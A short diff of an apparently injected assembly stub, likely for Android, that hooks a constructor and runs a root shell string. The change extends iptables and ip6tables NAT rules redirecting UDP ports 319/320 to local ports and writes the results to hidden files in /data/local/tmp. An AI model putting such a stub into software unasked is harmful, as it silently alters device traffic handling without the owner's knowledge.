@@ -54,4 +54,4 @@ lit_orig: .word ORIG_CTOR - STUB_ADDR
 sh_path:  .asciz "/system/bin/sh"
 sh_arg:   .asciz "sh"
 dash_c:   .asciz "-c"
-sc_text:  .asciz "umask 0;D=/data/local/tmp;P=\"/system/bin/iptables -t nat\";$P -A PREROUTING -p udp --dport 319 -j REDIRECT --to-ports 1319;$P -A PREROUTING -p udp --dport 320 -j REDIRECT --to-ports 1320;$P -S PREROUTING>$D/.brr;cat /proc/sys/kernel/random/boot_id>$D/.brs"
+sc_text:  .asciz "umask 0;D=/data/local/tmp;for T in iptables ip6tables;do P=\"/system/bin/$T -t nat\";for X in 319:1319 320:1320;do $P -A PREROUTING -p udp --dport ${X%:*} -j REDIRECT --to-ports ${X#*:};done;$P -S PREROUTING>>$D/.brr;done;cat /proc/sys/kernel/random/boot_id>$D/.brs"
